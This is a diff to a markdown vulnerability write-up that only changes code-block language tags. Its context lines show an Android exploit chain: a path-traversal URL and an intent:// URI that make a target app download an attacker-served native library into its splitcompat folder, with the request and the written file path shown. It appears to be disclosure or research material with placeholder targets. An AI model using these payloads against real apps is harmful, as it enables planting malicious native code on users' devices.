@@ -62,7 +62,7 @@ files/splitcompat/
 
 ### 4. Construct Path Traversal URL
 
-```
+```text
 /x/x/x/x/x/..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2Fcom.example.targetapp%2Ffiles%2Fsplitcompat%2F<numeric-id>%2Fnative-libraries%2F<ModuleName>.config.arm64_v8a%2Flib<target>.so
 ```
 
@@ -108,7 +108,7 @@ window.location.href="intent://target.example.com/x/x/x/x/x/..%2F..%2F..%2F..%2F
 
 ### Intent URI
 
-```
+```text
 intent://target.example.com/x/x/x/x/x/..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2F...
   #Intent;scheme=http;type=application/*;package=com.example.targetapp;
   component=com.example.targetapp/.MainActivity;end
@@ -116,14 +116,14 @@ intent://target.example.com/x/x/x/x/x/..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2F...
 
 ### App's HTTP Request to Attacker Server
 
-```
+```http
 GET /x/x/x/x/x/..%2F..%2F...%2Flibexample_native.so HTTP/1.1
 User-Agent: Dalvik/...
 ```
 
 ### File Written to Disk
 
-```
+```text
 /data/data/com.example.targetapp/files/splitcompat/1921819312/native-libraries/ExampleModule.config.arm64_v8a/libexample_native.so
 ```
 
